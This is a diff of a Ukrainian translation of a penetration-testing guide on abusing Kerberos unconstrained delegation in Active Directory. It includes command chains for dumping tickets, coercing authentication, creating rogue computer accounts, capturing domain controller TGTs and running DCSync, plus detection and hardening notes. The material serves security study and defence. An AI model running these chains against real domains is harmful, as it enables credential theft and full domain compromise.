@@ -1,14 +1,14 @@
-# Unconstrained Delegation
+# <span class="translation-source-anchor" id="unconstrained-delegation"></span>Необмежене делегування
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Unconstrained delegation
+## <span class="translation-source-anchor" id="unconstrained-delegation-1"></span>Необмежене делегування
 
-Це функція, яку адміністратор домену може налаштувати для будь-якого **Computer** у домені. Після цього щоразу, коли **користувач входить** на цей Computer, **копія TGT** цього користувача надсилатиметься **всередині TGS**, наданого DC, і **зберігатиметься в пам’яті LSASS**. Тож якщо ви маєте привілеї адміністратора на цій машині, ви зможете **dump квитки й видавати себе за користувачів** на будь-якій машині.
+Це функція, яку адміністратор домену може ввімкнути для будь-якого об’єкта **комп’ютера** у домені. Тоді щоразу, коли **користувач входить у систему** на комп’ютері, **копія TGT** цього користувача буде **надіслана в складі TGS** , наданого контролером домену, **і збережена в пам’яті LSASS**. Отже, якщо ви маєте права адміністратора на комп’ютері, то зможете **витягти квитки та видати себе за користувачів** на будь-якому комп’ютері.
 
-Отже, якщо адміністратор домену входить на Computer з увімкненою функцією "Unconstrained Delegation", а ви маєте локальні привілеї адміністратора на цій машині, то зможете dump квиток і видавати себе за адміністратора домену будь-де (domain privesc).
+Отже, якщо адміністратор домену увійде на комп’ютер, де ввімкнено функцію «Необмежене делегування», а ви маєте права локального адміністратора на цьому комп’ютері, то зможете витягти квиток і видавати себе за адміністратора домену будь-де (підвищення привілеїв у домені).
 
-**Знайти об’єкти Computer із цим атрибутом** можна, перевіривши, чи містить атрибут [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) значення [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>). Це можна зробити за допомогою LDAP-фільтра ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’, саме так це робить powerview:
+Знайти об’єкти комп’ютерів із цим атрибутом можна, **перевіривши, чи містить атрибут** [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) значення [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>). Це можна зробити за допомогою LDAP-фільтра ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’, саме так і працює powerview:
 
 ```bash
 # List unconstrained computers
@@ -32,41 +32,41 @@ Rubeus.exe dump
 Rubeus.exe monitor /interval:10 [/filteruser:<username>] #Check every 10s for new TGTs
 ```
 
-Завантажте квиток Administrator (або користувача-жертви) в пам’ять за допомогою **Mimikatz** або **Rubeus для** [**Pass the Ticket**](pass-the-ticket.md)**.**\
-Більше інформації: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
-[**Більше інформації про Unconstrained delegation на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
+Завантажте квиток адміністратора (або користувача-жертви) в пам’ять за допомогою **Mimikatz** або **Rubeus для** [**Pass the Ticket**](pass-the-ticket.md).\
+Детальніше: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
+[**Докладніше про необмежене делегування на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
 
-### **Примусова автентифікація**
+### <span class="translation-source-anchor" id="force-authentication"></span>**Примусова автентифікація**
 
-Якщо зловмиснику вдасться **скомпрометувати комп’ютер, якому дозволено "Unconstrained Delegation"**, він зможе **обманом змусити** **print-сервер** **автоматично ввійти** на нього, **зберігши TGT** у пам’яті сервера.\
-Потім зловмисник зможе виконати **атаку Pass the Ticket, щоб видати себе за** обліковий запис комп’ютера print-сервера.
+Якщо зловмиснику вдасться **скомпрометувати комп’ютер, на якому дозволено «Необмежене делегування»**, він зможе **обманом змусити** **сервер друку** **автоматично ввійти** на нього, **зберігши TGT** у пам’яті сервера.\
+Після цього зловмисник зможе виконати **атаку Pass the Ticket, щоб видати себе за** обліковий запис комп’ютера сервера друку.
 
-Щоб змусити print-сервер увійти на будь-яку машину, можна скористатися [**SpoolSample**](https://github.com/leechristensen/SpoolSample):
+Щоб змусити сервер друку ввійти на будь-який комп’ютер, можна скористатися [**SpoolSample**](https://github.com/leechristensen/SpoolSample):
 
 ```bash
 .\SpoolSample.exe <printmachine> <unconstrinedmachine>
 ```
 
-Якщо TGT надійшов від контролера домену, можна виконати [**DCSync attack**](acl-persistence-abuse/index.html#dcsync) і отримати всі хеші з DC.\
-[**Більше інформації про цю атаку — на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
+Якщо TGT належить контролеру домену, можна виконати [**атаку DCSync**](acl-persistence-abuse/index.html#dcsync) й отримати всі хеші з контролера домену.\
+[**Докладніше про цю атаку на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
 
-Ось інші способи **примусити до аутентифікації:**
+Тут наведено інші способи **примусово ініціювати автентифікацію:**
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-Також підійде будь-який інший примусовий механізм, який змушує жертву пройти аутентифікацію через **Kerberos** на хості з unconstrained delegation. У сучасних середовищах це часто означає заміну класичного сценарію PrinterBug на **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** або примусову аутентифікацію на основі **WebClient/WebDAV** — залежно від того, яка поверхня RPC доступна.
+Також підійде будь-який інший механізм примусу, який змушує жертву автентифікуватися за допомогою **Kerberos** на вашому вузлі з необмеженим делегуванням. У сучасних середовищах це часто означає заміну класичного сценарію PrinterBug на **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** або примус через **WebClient/WebDAV** — залежно від того, яка поверхня RPC доступна.
 
-### Зловживання обліковим записом користувача/служби з unconstrained delegation
+### <span class="translation-source-anchor" id="abusing-a-userservice-account-with-unconstrained-delegation"></span>Зловживання обліковим записом користувача/служби з необмеженим делегуванням
 
-Unconstrained delegation **не обмежується комп’ютерними об’єктами**. Обліковий запис **користувача/служби** також можна налаштувати з прапорцем `TRUSTED_FOR_DELEGATION`. У цьому випадку практична вимога полягає в тому, що обліковий запис має отримувати квитки служби Kerberos для **SPN, яким він володіє**.
+Необмежене делегування **не обмежується об’єктами комп’ютерів**. Для **облікового запису користувача/служби** також можна налаштувати атрибут `TRUSTED_FOR_DELEGATION`. У такому випадку потрібно, щоб обліковий запис отримував квитки служби Kerberos для **SPN, яким він володіє**.
 
-Це дає два дуже поширені сценарії для атак:
+Це відкриває два дуже поширені шляхи атаки:
 
-1. Ви отримуєте пароль/хеш облікового запису **користувача** з unconstrained delegation, а потім **додаєте SPN** до цього самого облікового запису.
-2. Обліковий запис уже має один або кілька SPN, але один із них вказує на **застаріле ім’я хоста або ім’я хоста, виведеного з експлуатації**; достатньо відновити відсутній **DNS A record**, щоб перехопити потік аутентифікації, не змінюючи набір SPN.<sup>[[8]](#references)</sup>
+1. Ви отримуєте пароль/хеш облікового запису **користувача** з необмеженим делегуванням, а потім **додаєте SPN** до цього самого облікового запису.
+2. Обліковий запис уже має один або кілька SPN, але один із них указує на **застаріле/виведене з експлуатації ім’я вузла**; щоб перехопити потік автентифікації, достатньо відновити відсутній **запис DNS типу A** , не змінюючи набір SPN.<sup>[[8]](#references)</sup>
 
 Мінімальний сценарій для Linux:
 
@@ -96,26 +96,26 @@ KRB5CCNAME=DC1\\$@<DOMAIN_FQDN>_krbtgt@<DOMAIN_FQDN>.ccache \
   secretsdump.py -k -no-pass -just-dc <DOMAIN_FQDN>/ -dc-ip <DC_IP>
 ```
 
-Нотатки:
+Notes:
 
-- Це особливо корисно, коли principal із **Unconstrained Delegation** — це **service account**, а у вас є лише його credentials, а не code execution на приєднаному до домену хості.
-- Якщо цільовий користувач уже має **застарілий SPN**, відновлення відповідного **DNS-запису** може бути менш помітним, ніж додавання нового SPN до AD.
-- У сучасних Linux-орієнтованих tradecraft використовують `addspn.py`, `dnstool.py`, `krbrelayx.py` і один coercion-примітив; для завершення ланцюжка не потрібно взаємодіяти з Windows-хостом.
+- Це особливо корисно, коли принципал із необмеженим делегуванням — це **обліковий запис служби** , а у вас є лише його облікові дані, але немає можливості виконувати код на приєднаному до домену вузлі.
+- Якщо цільовий користувач уже має **застарілий SPN**, відновлення відповідного **запису DNS** може бути менш помітним, ніж додавання нового SPN до AD.
+- У новітніх методах атак, орієнтованих на Linux, використовують `addspn.py`, `dnstool.py`, `krbrelayx.py` і один примітив для примусової автентифікації; для завершення ланцюжка не потрібно працювати на вузлі Windows.
 
-### Зловживання Unconstrained Delegation за допомогою створеного атакувальником комп’ютера
+### <span class="translation-source-anchor" id="abusing-unconstrained-delegation-with-an-attacker-created-computer"></span>Зловживання необмеженим делегуванням за допомогою створеного зловмисником комп’ютера
 
-У сучасних доменах часто встановлено `MachineAccountQuota > 0` (за замовчуванням 10), що дає змогу будь-якому автентифікованому principal створити до N об’єктів комп’ютерів. Якщо у вас також є токен-привілей `SeEnableDelegationPrivilege` (або еквівалентні права), ви можете налаштувати щойно створений комп’ютер як довірений для Unconstrained Delegation і збирати вхідні TGT від привілейованих систем.<sup>[[1]](#references)</sup>
+У сучасних доменах часто налаштовано `MachineAccountQuota > 0` (за замовчуванням — 10), що дає будь-якому автентифікованому принципалу змогу створювати до N об’єктів комп’ютерів. Якщо у вас також є привілей маркера `SeEnableDelegationPrivilege` (або еквівалентні права), можна налаштувати щойно створений комп’ютер як довірений для необмеженого делегування та збирати вхідні TGT від привілейованих систем.<sup>[[1]](#references)</sup>
 
-Загальна послідовність дій:
+Загальна схема:
 
-1) Створіть комп’ютер, яким ви керуєте.
+1) Створіть комп’ютер, який контролюєте ви
 
 ```bash
 # Impacket addcomputer.py (any authenticated user if MachineAccountQuota > 0)
 addcomputer.py -computer-name <FAKEHOST> -computer-pass '<Strong.Passw0rd>' -dc-ip <DC_IP> <DOMAIN>/<USER>:'<PASS>'
 ```
 
-2) Зробіть так, щоб фальшиве ім’я хоста резолвилося в домені
+2) Зробіть підроблене ім’я вузла доступним для розпізнавання в домені
 
 ```bash
 # krbrelayx dnstool.py - add an A record for the host FQDN to point to your listener IP
@@ -124,7 +124,7 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
   -dns-ip <DC_IP> <DC_FQDN>
 ```
 
-3) Увімкніть Unconstrained Delegation на контрольованому зловмисником комп’ютері
+3) Увімкніть необмежене делегування на комп’ютері під контролем зловмисника
 
 ```bash
 # Requires SeEnableDelegationPrivilege (commonly held by domain admins or delegated admins)
@@ -132,9 +132,9 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
 bloodyAD -d <DOMAIN_FQDN> -u <USER> -p '<PASS>' --host <DC_FQDN> add uac '<FAKEHOST>$' -f TRUSTED_FOR_DELEGATION
 ```
 
-Чому це працює: за використання unconstrained delegation LSA на комп’ютері з увімкненою делегацією кешує вхідні TGT. Якщо змусити DC або привілейований сервер автентифікуватися на вашому підробленому хості, його машинний TGT буде збережено, і його можна буде експортувати.
+Чому це працює: за необмеженого делегування LSA на комп’ютері з увімкненим делегуванням кешує вхідні TGT. Якщо змусити контролер домену або привілейований сервер автентифікуватися на вашому підробленому вузлі, його машинний TGT буде збережено й його можна буде експортувати.
 
-4) Запустіть krbrelayx в режимі експорту та підготуйте матеріали Kerberos
+4) Запустіть krbrelayx у режимі експорту й підготуйте матеріали Kerberos
 
 ```bash
 # Older labs often use RC4/NT hashes, but modern domains frequently negotiate AES for machine accounts.
@@ -145,7 +145,7 @@ python3 krbrelayx.py --aesKey <AES256_KEY> -dc-ip <DC_IP>
 python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SALT>' -dc-ip <DC_IP>
 ```
 
-5) Примусьте DC/сервери автентифікуватися на вашому підробленому хості
+5) Примусьте контролер домену/сервери автентифікуватися на вашому підробленому вузлі
 
 ```bash
 # netexec (CME fork) coerce_plus module supports multiple coercion vectors
@@ -153,14 +153,14 @@ python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SA
 netexec smb <DC_FQDN> -u '<FAKEHOST>$' -p '<Strong.Passw0rd>' -M coerce_plus -o LISTENER=<FAKEHOST>.<DOMAIN_FQDN> METHOD=PrinterBug
 ```
 
-krbrelayx зберігатиме файли ccache, коли автентифікується комп’ютер, наприклад:
+Коли комп’ютер проходить автентифікацію, krbrelayx зберігає файли ccache, наприклад:
 
 ```
 Got ticket for DC1$@DOMAIN.TLD [krbtgt@DOMAIN.TLD]
 Saving ticket in DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache
 ```
 
-6) Використайте перехоплений TGT комп’ютера DC для виконання DCSync
+6) Використайте перехоплений машинний TGT контролера домену для виконання DCSync
 
 ```bash
 # Create a krb5.conf for the realm (netexec helper)
@@ -178,36 +178,36 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
 
 Примітки та вимоги:
 
-- `MachineAccountQuota > 0` дає змогу створювати комп’ютери без привілеїв; інакше потрібні явні права.
-- Для встановлення `TRUSTED_FOR_DELEGATION` на комп’ютері потрібен `SeEnableDelegationPrivilege` (або права domain admin).
-- Налаштуйте перетворення імен на вашу підставну машину (DNS A record), щоб DC міг підключитися до неї за FQDN.
-- Для coercion потрібен придатний вектор (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN тощо). Якщо можливо, вимкніть їх на DC.
-- Якщо для облікового запису жертви встановлено **"Account is sensitive and cannot be delegated"** або він входить до групи **Protected Users**, forwarded TGT не буде включено до service ticket, тож цей ланцюжок не дасть придатного для повторного використання TGT.<sup>[[9]](#references)</sup>
-- Якщо на клієнті/сервері, що проходить автентифікацію, увімкнено **Credential Guard**, Windows блокує **Kerberos unconstrained delegation**, що з погляду оператора може призвести до збою шляхів coercion, які інакше були б придатними.
+- `MachineAccountQuota > 0` дає змогу створювати об’єкти комп’ютерів без привілеїв; інакше потрібні відповідні явні права.
+- Щоб установити для комп’ютера `TRUSTED_FOR_DELEGATION`, потрібен привілей `SeEnableDelegationPrivilege` (або права адміністратора домену).
+- Переконайтеся, що ім’я вашого підробленого вузла розпізнається (запис DNS типу A), аби контролер домену міг звернутися до нього за повним доменним ім’ям.
+- Для примусової автентифікації потрібен придатний вектор (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN тощо). Якщо можливо, вимкніть їх на контролерах домену.
+- Якщо обліковий запис жертви позначено як **«Обліковий запис є конфіденційним і не може делегуватися»** або він є членом групи **Protected Users**, пересланий TGT не буде включено до квитка служби, тож цей ланцюжок не дасть змоги отримати повторно використовуваний TGT.<sup>[[9]](#references)</sup>
+- Якщо на клієнті/сервері, що проходить автентифікацію, увімкнено **Credential Guard** , Windows блокує **необмежене делегування Kerberos**, через що з погляду оператора можуть не спрацювати навіть шляхи примусу, які за інших умов були б дійсними.
 
-Ідеї для виявлення та посилення захисту:
+Ідеї щодо виявлення та посилення захисту:
 
-- Сповіщайте про Event ID 4741 (створено обліковий запис комп’ютера) і 4742/4738 (змінено обліковий запис комп’ютера/користувача), коли встановлено UAC `TRUSTED_FOR_DELEGATION`.
-- Відстежуйте незвичні додавання DNS A record у зоні домену.
-- Слідкуйте за сплесками подій 4768/4769 з неочікуваних хостів і автентифікацією DC на хостах, що не є DC.
-- Обмежте `SeEnableDelegationPrivilege` мінімально необхідним колом користувачів, за можливості встановіть `MachineAccountQuota=0` і вимкніть Print Spooler на DC. Увімкніть підписування LDAP і channel binding.
+- Створюйте сповіщення про події з ID 4741 (створено обліковий запис комп’ютера) та 4742/4738 (змінено обліковий запис комп’ютера/користувача), якщо встановлено UAC `TRUSTED_FOR_DELEGATION`.
+- Відстежуйте незвичні додавання записів DNS типу A до зони домену.
+- Стежте за сплесками подій 4768/4769 з неочікуваних вузлів, а також за автентифікацією на контролері домену з вузлів, що не є контролерами домену.
+- Обмежте `SeEnableDelegationPrivilege` мінімальною кількістю облікових записів, за можливості встановіть `MachineAccountQuota=0` і вимкніть Print Spooler на контролерах домену. Увімкніть підписування LDAP і прив’язування до каналу.
 
-### Пом’якшення наслідків
+### <span class="translation-source-anchor" id="mitigation"></span>Захист
 
-- Обмежте входи DA/Admin лише конкретними службами.
-- Для привілейованих облікових записів встановіть "Account is sensitive and cannot be delegated".
+- Обмежте входи DA/Admin для певних служб
+- Для привілейованих облікових записів установіть параметр «Обліковий запис є конфіденційним і не може делегуватися».
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [HTB: Delegate — облікові дані SYSVOL → Targeted Kerberoast → Unconstrained Delegation → DCSync до DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [1] [HTB: Delegate — облікові дані SYSVOL → цільований Kerberoast → необмежене делегування → DCSync до DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 - [2] [harmj0y – S4U2Pwnage](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)
-- [3] [ired.team – компрометація домену через unrestricted delegation](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
+- [3] [ired.team – компрометація домену через необмежене делегування](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
 - [4] [krbrelayx](https://github.com/dirkjanm/krbrelayx)
 - [5] [Impacket addcomputer.py](https://github.com/fortra/impacket)
 - [6] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
 - [7] [netexec (форк CME)](https://github.com/Pennyw0rth/NetExec)
-- [8] [Praetorian – Unconstrained Delegation в Active Directory](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
+- [8] [Praetorian – необмежене делегування в Active Directory](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
 - [9] [Microsoft Learn – група безпеки Protected Users](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
-- [10] [ired.team – компрометація домену через DC print server і Kerberos delegation](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
+- [10] [ired.team – компрометація домену через сервер друку контролера домену та делегування Kerberos](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
 
 {{#include ../../banners/hacktricks-training.md}}
